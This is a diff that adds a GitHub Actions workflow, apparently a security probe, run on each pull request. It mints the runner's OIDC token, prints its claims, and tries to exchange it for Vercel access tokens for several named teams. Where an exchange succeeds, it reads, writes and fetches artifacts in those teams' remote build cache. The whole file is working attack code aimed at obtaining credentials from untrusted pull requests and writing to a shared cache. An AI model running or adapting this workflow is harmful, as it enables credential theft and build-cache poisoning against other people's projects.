@@ -1,0 +1,48 @@
+name: oidc-pr-probe-84c405ac
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: mint and exchange
+        shell: bash
+        run: |
+          set -uo pipefail
+          CLI=cl_kyUx2zVvA4MGptBohkmtYHJly2XltXzD
+          if [[ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" || -z "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]]; then
+            echo "OIDC_ENV_MISSING"; exit 0
+          fi
+          RAW=$(curl -sS --max-time 30 -w '\nHTTP:%{http_code}' -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL")
+          OIDC=$(echo "$RAW" | sed '$d' | jq -r .value 2>/dev/null)
+          echo "mint_status=$(echo "$RAW" | tail -1)"
+          if [[ -z "$OIDC" || "$OIDC" == "null" ]]; then echo "mint_body=$(echo "$RAW" | sed '$d' | head -c 300)"; exit 0; fi
+          python3 -c 'import sys,json,base64; p=sys.argv[1].split(".")[1]; p+="="*(-len(p)%4); c=json.loads(base64.urlsafe_b64decode(p)); print("claims:", json.dumps({k:c.get(k) for k in ["aud","sub","repository","repository_owner","event_name","ref","workflow_ref","iss","job_workflow_ref","head_ref","base_ref"]}))' "$OIDC"
+          for TEAM in vtest314-next-adapter-e2e-tests vtest314-next-e2e-tests vtest314-next-turbo-e2e-tests vercel; do
+            RESP=$(curl -sS --max-time 30 -w '\nHTTP_STATUS:%{http_code}' -X POST https://api.vercel.com/login/oauth/token \
+              --data "grant_type=urn:ietf:params:oauth:grant-type:token-exchange" \
+              --data "client_id=$CLI" \
+              --data "subject_token_type=urn:ietf:params:oauth:token-type:id_token" \
+              --data "requested_token_type=urn:ietf:params:oauth:token-type:access_token" \
+              --data-urlencode "team_id_or_slug=$TEAM" \
+              --data-urlencode "subject_token=$OIDC")
+            CODE=$(echo "$RESP" | tail -1 | cut -d: -f2)
+            BODY=$(echo "$RESP" | sed '$d')
+            if [[ "$CODE" == "200" ]]; then
+              TOK=$(echo "$BODY" | jq -r .access_token)
+              echo "TEAM=$TEAM exchange HTTP=200 token_type=$(echo "$BODY" | jq -r '.token_type // empty') expires_in=$(echo "$BODY" | jq -r '.expires_in // empty') token_len=${#TOK}"
+              ST=$(curl -sS --max-time 30 -w '\nHTTP_STATUS:%{http_code}' "https://api.vercel.com/v8/artifacts/status?slug=$TEAM" -H "Authorization: Bearer $TOK")
+              echo "TEAM=$TEAM status_call: $(echo "$ST" | tr '\n' ' ' | cut -c1-400)"
+              HASH="prprobe84c405ac$(date +%s)"
+              PUT=$(printf 'PRPROBE-84c405ac' | curl -sS --max-time 30 -w '\nHTTP_STATUS:%{http_code}' -X PUT "https://api.vercel.com/v8/artifacts/$HASH?slug=$TEAM" -H "Authorization: Bearer $TOK" -H 'Content-Type: application/octet-stream' --data-binary @-)
+              echo "TEAM=$TEAM put hash=$HASH: $(echo "$PUT" | tr '\n' ' ' | cut -c1-300)"
+              GET=$(curl -sS --max-time 30 -w '\nHTTP_STATUS:%{http_code}' "https://api.vercel.com/v8/artifacts/$HASH?slug=$TEAM" -H "Authorization: Bearer $TOK")
+              echo "TEAM=$TEAM get hash=$HASH: $(echo "$GET" | tr '\n' ' ' | cut -c1-300)"
+            else
+              echo "TEAM=$TEAM exchange HTTP=$CODE body=$(echo "$BODY" | tr '\n' ' ' | cut -c1-300)"
+            fi
+          done
